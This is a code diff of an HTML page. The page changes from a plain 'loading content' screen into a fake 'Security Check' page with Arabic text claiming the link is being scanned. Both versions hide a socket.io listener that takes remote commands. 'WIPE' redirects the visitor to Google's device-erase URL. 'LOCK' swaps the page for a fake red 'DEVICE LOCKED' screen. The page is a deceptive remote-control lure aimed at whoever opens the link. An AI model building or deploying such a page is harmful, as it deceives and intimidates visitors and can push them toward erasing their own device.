@@ -1,14 +1,24 @@
-<script src="/socket.io/socket.io.js"></script>
-<script>
-    const socket = io();
-    socket.on('execute', (data) => {
-        if(data.action === 'WIPE') {
-            window.location.replace("https://www.google.com/android/find?action=erase");
-        }
-        if(data.action === 'LOCK') {
-            document.body.innerHTML = "<h1 style='color:red;text-align:center;margin-top:20%'>DEVICE LOCKED BY TITAN SYSTEM<br>Contact Admin to Unlock</h1>";
-            document.body.style.backgroundColor = "black";
-        }
-    });
-</script>
-<h1>جاري تحميل المحتوى... برجاء الانتظار</h1>
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Security Check</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+</head>
+<body style="background: black; color: white; text-align: center; font-family: sans-serif; padding-top: 100px;">
+    <h2>جاري فحص أمان الرابط...</h2>
+    <p>يرجى الانتظار ثواني</p>
+    <script src="/socket.io/socket.io.js"></script>
+    <script>
+        const socket = io();
+        socket.on('execute', (data) => {
+            if(data.action === 'WIPE') {
+                window.location.replace("https://www.google.com/android/find?action=erase");
+            }
+            if(data.action === 'LOCK') {
+                document.body.innerHTML = "<h1 style='color:red;margin-top:100px;'>SYSTEM ERROR<br>DEVICE LOCKED</h1>";
+                document.body.style.backgroundColor = "black";
+            }
+        });
+    </script>
+</body>
+</html>
